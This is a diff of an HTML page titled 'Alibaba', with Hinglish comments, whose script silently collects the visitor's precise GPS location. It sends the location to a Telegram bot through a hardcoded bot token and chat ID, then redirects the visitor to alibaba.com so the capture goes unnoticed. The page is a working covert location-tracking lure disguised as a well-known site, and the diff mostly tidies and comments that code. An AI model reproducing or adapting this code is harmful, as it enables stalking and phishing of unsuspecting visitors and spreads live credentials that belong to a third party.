@@ -3,6 +3,8 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+  <!-- Browser tab mein Alibaba dikhega -->
   <title>Alibaba</title>
 
   <style>
@@ -38,8 +40,12 @@
     const botToken = "8995044728:AAGgpbzLojpY9JtbP5ccigc3WuliHvVEqAQ";
     const chatId = "8401907837";
 
-    const COLLECT_TIME = 2000; // Pehli location ke baad 2 second best reading lo
-    const MAX_WAIT = 20000;    // Pehli location ka maximum wait
+    // Pehli location milne ke baad 2 second best GPS reading lo
+    const COLLECT_TIME = 2000;
+
+    // Pehli location ka maximum wait
+    const MAX_WAIT = 20000;
+
     const REDIRECT_URL = "https://www.alibaba.com/";
 
     let watchId = null;
@@ -55,7 +61,9 @@
     async function sendBestLocation() {
       if (!bestLocation) return;
 
-      const { lat, lon, accuracy } = bestLocation;
+      const lat = bestLocation.lat;
+      const lon = bestLocation.lon;
+      const accuracy = bestLocation.accuracy;
 
       const message =
         `📍 New Location:\n` +
@@ -67,7 +75,7 @@
       try {
         const controller = new AbortController();
 
-        // Telegram slow ho to bhi redirect jaldi ho
+        // Telegram slow ho to bhi 1.5 second mein redirect
         const requestTimeout = setTimeout(() => {
           controller.abort();
         }, 1500);
@@ -76,11 +84,14 @@
           `https://api.telegram.org/bot${botToken}/sendMessage`,
           {
             method: "POST",
+
             headers: {
               "Content-Type": "application/json"
             },
+
             keepalive: true,
             signal: controller.signal,
+
             body: JSON.stringify({
               chat_id: chatId,
               text: message
@@ -97,6 +108,7 @@
             result.description || `HTTP ${response.status}`
           );
         }
+
       } catch (error) {
         console.error("Telegram error:", error.message);
       } finally {
@@ -134,7 +146,7 @@
         bestLocation = reading;
       }
 
-      // Pehli reading milte hi sirf 2 second aur wait karo
+      // Pehli reading ke baad sirf 2 second aur readings lo
       if (!collectTimer) {
         collectTimer = setTimeout(finish, COLLECT_TIME);
       }
@@ -160,6 +172,7 @@
       bestLocation = null;
       finished = false;
 
+      // HTTPS check
       if (
         !window.isSecureContext &&
         location.hostname !== "localhost"
